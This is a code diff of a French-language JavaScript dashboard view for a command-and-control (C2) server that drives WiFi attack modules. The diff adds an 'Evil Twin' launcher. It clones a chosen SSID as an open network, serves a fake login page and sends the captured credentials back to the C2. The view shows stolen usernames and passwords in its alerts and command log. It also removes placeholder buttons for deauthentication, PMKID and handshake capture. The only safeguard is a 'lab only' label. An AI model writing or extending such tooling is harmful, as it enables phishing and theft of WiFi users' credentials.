@@ -1,23 +1,16 @@
-// Vue Commandes : envoi, suivi des acquittements, historique.
+// Vue Commandes : uniquement les fonctionnalités existantes (scan, état, intervalle,
+// pause/reprise, evil twin lab, STA, purge) + console de suivi modulaire.
 import { sendCommand, getAcks, clearData } from "../api.js";
 import { on, state } from "../store.js";
 import { esc, clock, num } from "../ui/dom.js";
 import { toast } from "../ui/toast.js";
-
-const OFFLINE_OPS = [
-  ["Désauthentification", "deauth"],
-  ["Capture PMKID", "pmkid"],
-  ["Capture handshake", "handshake"],
-  ["Evil Twin", "evil_twin"],
-  ["Portail captif", "portal"],
-  ["Tunnel WiFi → 4G", "tunnel"],
-];
+import { openJobConsole, reopenJobConsole, jobConsoleState } from "../ui/jobConsole.js";
 
 export function mount(root, ctx) {
   root.innerHTML = `
     <div class="grid cols-2">
       <div class="card">
-        <div class="card-head"><h2>Commandes autorisées</h2></div>
+        <div class="card-head"><h2>Session de scan</h2></div>
         <div class="card-body stack">
           <div class="row">
             <button class="btn primary" data-cmd="scan">Scanner maintenant</button>
@@ -27,24 +20,55 @@ export function mount(root, ctx) {
             <input id="cm-interval" type="number" min="0" max="3600" step="30" placeholder="intervalle (s)" style="flex:1">
             <button class="btn" data-cmd="interval">Appliquer</button>
           </div>
-          <p class="muted" style="margin:0;font-size:12px">Intervalle : 0 = continu, sinon 60 à 3600 s. Les réponses arrivent sur le flux <code>ack</code>.</p>
+          <p class="muted small">0 = continu, sinon 60 à 3600 s.</p>
         </div>
       </div>
       <div class="card">
-        <div class="card-head"><h2>Capacités d'audit</h2><span class="spacer"></span><span class="badge warn">non exposées au C2</span></div>
+        <div class="card-head"><h2>Radio</h2><span class="spacer"></span><span class="badge acc">F15</span></div>
         <div class="card-body stack">
           <div class="row">
-            ${OFFLINE_OPS.map(([label, op]) => `<button class="btn" data-op="${op}" title="Disponible quand le firmware exposera la commande ${op}">${esc(label)}</button>`).join("")}
+            <button class="btn" data-cmd="pause">Pause</button>
+            <button class="btn" data-cmd="resume">Reprendre</button>
           </div>
-          <p class="muted" style="margin:0;font-size:12px">Ces opérations existent côté module mais ne sont pas encore exposées par l'API du serveur ; les boutons seront activés à la publication de la commande correspondante.</p>
+          <p class="muted small">« Pause » garde la radio au repos (scan suspendu) jusqu'à « Reprendre ». Tout travail en cours est arrêté par « Reprendre ».</p>
         </div>
       </div>
     </div>
+
     <div class="card">
       <div class="card-head">
-        <h2>Données collectées</h2>
-        <span class="spacer"></span>
-        <span class="badge bad">action destructive</span>
+        <h2>Evil Twin</h2><span class="spacer"></span><span class="badge warn">lab</span>
+      </div>
+      <div class="card-body stack">
+        <div class="row">
+          <input id="cm-evil" placeholder="SSID du réseau à cloner" style="flex:1;min-width:200px">
+          <select id="cm-evil-dur" title="Durée">
+            <option value="120">2 min</option>
+            <option value="300">5 min</option>
+            <option value="600" selected>10 min</option>
+            <option value="1800">30 min</option>
+          </select>
+          <button class="btn danger" id="cm-evil-run">Lancer l'Evil Twin</button>
+        </div>
+        <p class="muted small">Crée un réseau ouvert au nom du SSID ciblé, sert une page de connexion factice et remonte les identifiants au C2. Usage laboratoire / matériel autorisé uniquement.</p>
+      </div>
+    </div>
+
+    <div class="card">
+      <div class="card-head"><h2>Connexion STA</h2></div>
+      <div class="card-body stack">
+        <div class="row">
+          <input id="cm-ssid" placeholder="SSID à joindre" style="flex:1;min-width:160px">
+          <input id="cm-pass" type="password" placeholder="mot de passe (vide = ouvert)" style="flex:1;min-width:160px">
+          <button class="btn" data-cmd="sta">Rejoindre</button>
+        </div>
+        <p class="muted small">Suspend le scan le temps d'obtenir une IP, puis rend la main.</p>
+      </div>
+    </div>
+
+    <div class="card">
+      <div class="card-head">
+        <h2>Données collectées</h2><span class="spacer"></span><span class="badge bad">destructif</span>
       </div>
       <div class="card-body stack">
         <div class="row">
@@ -52,7 +76,7 @@ export function mount(root, ctx) {
           <span class="mono" id="cm-counts">—</span>
         </div>
         <div class="row">
-          <label class="sr-only" for="cm-scope">Périmètre de la purge</label>
+          <label class="sr-only" for="cm-scope">Périmètre</label>
           <select id="cm-scope">
             <option value="captures">Captures (réseaux, observations, sessions)</option>
             <option value="commands">Journal des commandes</option>
@@ -61,106 +85,154 @@ export function mount(root, ctx) {
           <input id="cm-confirm" type="text" placeholder="Tapez EFFACER pour confirmer" autocomplete="off" style="flex:1;min-width:220px">
           <button class="btn danger" id="cm-clear" disabled>Purger</button>
         </div>
-        <p class="muted" style="margin:0;font-size:12px">Suppression définitive en base SQLite. Les modules et leur état ne sont pas supprimés. L'action est irréversible.</p>
+        <p class="muted small">Suppression définitive en base SQLite. Les modules ne sont pas supprimés.</p>
       </div>
     </div>
+
     <div class="card">
       <div class="card-head"><h2>Journal des commandes</h2><span class="spacer"></span><span class="muted" id="cm-count"></span></div>
-      <div class="card-body tight"><ul id="cm-log" style="list-style:none;margin:0;padding:0;font-family:var(--mono);font-size:12px"></ul></div>
+      <div class="card-body tight"><ul id="cm-log"></ul></div>
     </div>`;
 
   const pending = new Map(); // rid -> li
-  const seen = new Set();    // n d'acquittements déjà affichés (SSE + repli)
+  const seen = new Set();
   let lastN = 0;
 
+  /* ----------------------------- journal ----------------------------- */
   function logLine(kind, text, sub = "") {
     const li = document.createElement("li");
-    li.style.cssText = "padding:7px 12px;border-bottom:1px solid var(--line-soft);display:flex;gap:10px;align-items:baseline";
-    const icon = kind === "ok" ? "✔" : kind === "bad" ? "✘" : "…";
-    const color = kind === "ok" ? "var(--ok)" : kind === "bad" ? "var(--bad)" : "var(--dim)";
-    li.innerHTML = `<span style="color:${color};min-width:14px">${icon}</span>
-      <span style="flex:1">${esc(text)}</span>
-      ${sub ? `<span class="muted" style="font-size:11px">${esc(sub)}</span>` : ""}`;
+    li.className = `log-line ${kind}`;
+    li.innerHTML = `<span class="ic">${kind === "ok" ? "✔" : kind === "bad" ? "✘" : "…"}</span>
+      <span class="txt">${esc(text)}</span>
+      ${sub ? `<span class="sub">${esc(sub)}</span>` : ""}`;
     return li;
   }
 
-  function renderAck(a, rid) {
+  function ackSummary(p) {
+    if (p.cmd === "capture") return `capture ${p.ssid} : ${p.user} / ${p.pass}`;
+    if (p.cmd === "job") return `travail ${p.job} ${p.ok === false ? "en erreur : " + (p.err || "?") : "terminé"}`;
+    return `${p.cmd || "?"}${p.s != null ? " = " + p.s : ""}${p.err ? " — " + p.err : ""}`;
+  }
+
+  function renderAck(a) {
+    const p = a.payload || {};
+    const ok = p.ok !== false && !p.err;
     if (a.n != null) {
       if (seen.has(a.n)) return;
       seen.add(a.n);
       lastN = Math.max(lastN, a.n);
     }
-    const p = a.payload || {};
-    const ok = p.ok === true || p.ok === undefined && !p.err;
-    const summary = p.err ? `${p.cmd || "?"} — erreur : ${p.err}`
-      : `${p.cmd || "?"}${p.s != null ? ` = ${p.s}` : ""}${p.fw ? ` · fw ${p.fw}` : ""}`;
-    const li = pending.get(rid ?? a.rid);
-    if (li) {
-      li.dataset.kind = ok ? "ok" : "bad";
-      li.firstElementChild.textContent = ok ? "✔" : "✘";
-      li.firstElementChild.style.color = ok ? "var(--ok)" : "var(--bad)";
-      li.children[1].textContent = summary;
-      pending.delete(rid ?? a.rid);
-    } else {
-      const row = logLine(ok ? "ok" : "bad", summary, `${a.device} · ${clock(a.received_at)}`);
-      document.getElementById("cm-log").prepend(row);
+    if (p.cmd === "capture") {
+      toast({ title: "Identifiants capturés", sub: `${p.ssid} — ${p.user}`, kind: "bad", ttl: 9000 });
+      document.getElementById("cm-log").prepend(logLine("bad", ackSummary(p), `${a.device} · ${clock(a.received_at)}`));
+      return;
     }
-    toast({ title: ok ? "Acquittement reçu" : "Commande en erreur", sub: `${a.device} — ${summary}`, kind: ok ? "ok" : "bad", ttl: 4000 });
-  }
-
-  async function loadHistory() {
-    try {
-      const acks = await getAcks(0);
-      const list = acks.slice(0, 40).reverse();
-      const host = document.getElementById("cm-log");
-      host.innerHTML = "";
-      for (const a of list) {
-        seen.add(a.n);
-        lastN = Math.max(lastN, a.n);
-        const p = a.payload || {};
-        const ok = p.ok === true || (p.ok === undefined && !p.err);
-        host.prepend(logLine(ok ? "ok" : "bad",
-          `${p.cmd || "?"}${p.s != null ? ` = ${p.s}` : ""}${p.err ? ` — ${p.err}` : ""}`,
-          `${a.device} · ${clock(a.received_at)}`));
+    if (p.cmd === "job") {
+      for (const [rid, li] of pending) {
+        if (li.dataset.cmd === p.job) {
+          li.className = `log-line ${ok ? "ok" : "bad"}`;
+          li.querySelector(".ic").textContent = ok ? "✔" : "✘";
+          li.querySelector(".sub").textContent = `${a.device} · terminé`;
+          pending.delete(rid);
+          break;
+        }
       }
-      document.getElementById("cm-count").textContent = `${acks.length} réponses`;
-    } catch { /* ignore */ }
+    }
+    toast({ title: ok ? "Acquittement reçu" : "Commande en erreur", sub: `${a.device} — ${ackSummary(p)}`, kind: ok ? "ok" : "bad", ttl: 4000 });
   }
 
   async function send(cmd, extra = {}) {
     if (!state.deviceId) return toast({ title: "Aucun module", sub: "Sélectionnez un module.", kind: "warn" });
     const li = logLine("wait", `${cmd} → ${state.deviceId}`, "en attente");
+    li.dataset.cmd = cmd;
     document.getElementById("cm-log").prepend(li);
     try {
       const { rid } = await sendCommand(state.deviceId, cmd, extra);
-      li.children[1].textContent = `${cmd} → ${state.deviceId} (rid ${rid})`;
+      li.querySelector(".txt").textContent = `${cmd} → ${state.deviceId} (rid ${rid})`;
       pending.set(rid, li);
       setTimeout(() => {
         if (pending.get(rid) === li) {
           pending.delete(rid);
-          li.firstElementChild.textContent = "✘";
-          li.firstElementChild.style.color = "var(--bad)";
-          li.lastElementChild.textContent = "pas de réponse (30 s)";
+          li.className = "log-line bad";
+          li.querySelector(".ic").textContent = "✘";
+          li.querySelector(".sub").textContent = "pas d'acquittement (30 s)";
         }
       }, 30000);
+      return rid;
     } catch (e) {
-      li.firstElementChild.textContent = "✘";
-      li.firstElementChild.style.color = "var(--bad)";
-      li.lastElementChild.textContent = e.message;
+      li.className = "log-line bad";
+      li.querySelector(".ic").textContent = "✘";
+      li.querySelector(".sub").textContent = e.message;
+      return null;
     }
   }
 
+  /* ----------------------------- actions ----------------------------- */
   root.querySelectorAll("[data-cmd]").forEach((b) => b.addEventListener("click", () => {
-    if (b.dataset.cmd === "interval") {
+    const cmd = b.dataset.cmd;
+    if (cmd === "interval") {
       const v = root.querySelector("#cm-interval").value;
       if (v === "") return toast({ title: "Intervalle manquant", kind: "warn" });
       send("interval", { s: Number(v) });
+    } else if (cmd === "sta") {
+      const ssid = root.querySelector("#cm-ssid").value.trim();
+      const pass = root.querySelector("#cm-pass").value;
+      if (!ssid) return toast({ title: "SSID manquant", kind: "warn" });
+      send("sta", { ssid, pass });
     } else {
-      send(b.dataset.cmd);
+      send(cmd);
     }
   }));
 
-  /* ---- Purge des données ---- */
+  const evilBtn = root.querySelector("#cm-evil-run");
+  function syncEvilButton() {
+    const st = jobConsoleState();
+    if (st.exists) {
+      evilBtn.textContent = "Ouvrir le suivi";
+      evilBtn.classList.remove("danger");
+      evilBtn.classList.add("primary");
+      evilBtn.title = `${st.title} — ${st.ended ? "terminé" : "en cours"}`;
+    } else {
+      evilBtn.textContent = "Lancer l'Evil Twin";
+      evilBtn.classList.add("danger");
+      evilBtn.classList.remove("primary");
+      evilBtn.title = "Lab uniquement";
+    }
+    // Le travail est fini : solder la ligne « evil » du journal même si l'ack a été manqué par le flux.
+    if (st.exists && st.ended) {
+      for (const [rid, li] of pending) {
+        if (li.dataset.cmd === st.job) {
+          li.className = `log-line ${st.state === "ok" ? "ok" : "bad"}`;
+          li.querySelector(".ic").textContent = st.state === "ok" ? "✔" : "✘";
+          li.querySelector(".sub").textContent = "terminé";
+          pending.delete(rid);
+          break;
+        }
+      }
+    }
+  }
+  evilBtn.addEventListener("click", async () => {
+    if (jobConsoleState().exists) {          // un suivi existe : on l'ouvre, on ne relance pas
+      reopenJobConsole();
+      return;
+    }
+    const ssid = root.querySelector("#cm-evil").value.trim();
+    const dur = Number(root.querySelector("#cm-evil-dur").value);
+    if (!ssid) return toast({ title: "SSID cible manquant", kind: "warn" });
+    if (!confirm(`Lancer l'Evil Twin sur « ${ssid} » ? (lab uniquement)`)) return;
+    const rid = await send("evil", { ssid, dur });
+    openJobConsole({
+      job: "evil",
+      title: `Evil Twin — ${ssid}`,
+      subtitle: "Portail captif · usage laboratoire",
+      device: state.deviceId,
+      rid,
+      fields: [["SSID cible", ssid], ["Durée", `${dur} s`], ["Module", state.deviceId]],
+    });
+    syncEvilButton();
+  });
+
+  /* ------------------------------ purge ------------------------------ */
   function renderCounts() {
     const c = state.summary?.counts;
     document.getElementById("cm-counts").textContent = c
@@ -173,7 +245,6 @@ export function mount(root, ctx) {
   confirmInput.addEventListener("input", () => {
     clearBtn.disabled = confirmInput.value.trim().toUpperCase() !== "EFFACER";
   });
-
   clearBtn.addEventListener("click", async () => {
     const scope = document.getElementById("cm-scope").value;
     if (confirmInput.value.trim().toUpperCase() !== "EFFACER") return;
@@ -184,7 +255,7 @@ export function mount(root, ctx) {
       const total = Object.values(res.deleted || {}).reduce((a, b) => a + b, 0);
       toast({ title: "Données purgées", sub: `${num(total)} ligne(s) supprimée(s)`, kind: "ok" });
       lastN = 0; seen.clear();
-      if (scope !== "captures") loadHistory().catch(() => {});
+      if (scope !== "captures") loadHistory();
       confirmInput.value = "";
       ctx.refresh?.();
     } catch (e) {
@@ -195,20 +266,38 @@ export function mount(root, ctx) {
     }
   });
 
-  const offSum = on("summary", renderCounts);
-  renderCounts();
+  /* ---------------------------- historique ---------------------------- */
+  async function loadHistory() {
+    try {
+      const acks = await getAcks(0);
+      const list = acks.slice(0, 60).reverse();
+      const host = document.getElementById("cm-log");
+      host.innerHTML = "";
+      for (const a of list) {
+        seen.add(a.n);
+        lastN = Math.max(lastN, a.n);
+        const p = a.payload || {};
+        const ok = p.ok !== false && !p.err;
+        host.prepend(logLine(ok ? "ok" : "bad", ackSummary(p), `${a.device} · ${clock(a.received_at)}`));
+      }
+      document.getElementById("cm-count").textContent = `${acks.length} réponses`;
+    } catch { /* serveur indisponible */ }
+  }
 
-  const offAck = on("ack", (a) => renderAck(a, a.rid));
+  const offAck = on("ack", renderAck);
+  const offSum = on("summary", renderCounts);
+  const offJob = on("jobconsole", syncEvilButton);
+  syncEvilButton();
+  renderCounts();
   loadHistory();
 
-  // Repli si le flux SSE n'est pas disponible : interrogation périodique.
   const poll = setInterval(async () => {
     if (state.stream === "open") return;
     try {
       const acks = await getAcks(lastN);
-      for (const a of acks.slice().reverse()) renderAck(a, a.rid);
-    } catch { /* ignorer */ }
+      for (const a of acks.slice().reverse()) renderAck(a);
+    } catch { /* ignore */ }
   }, 6000);
 
-  return { destroy() { offAck(); offSum(); clearInterval(poll); }, refresh: loadHistory };
+  return { destroy() { offAck(); offSum(); offJob(); clearInterval(poll); }, refresh: loadHistory };
 }
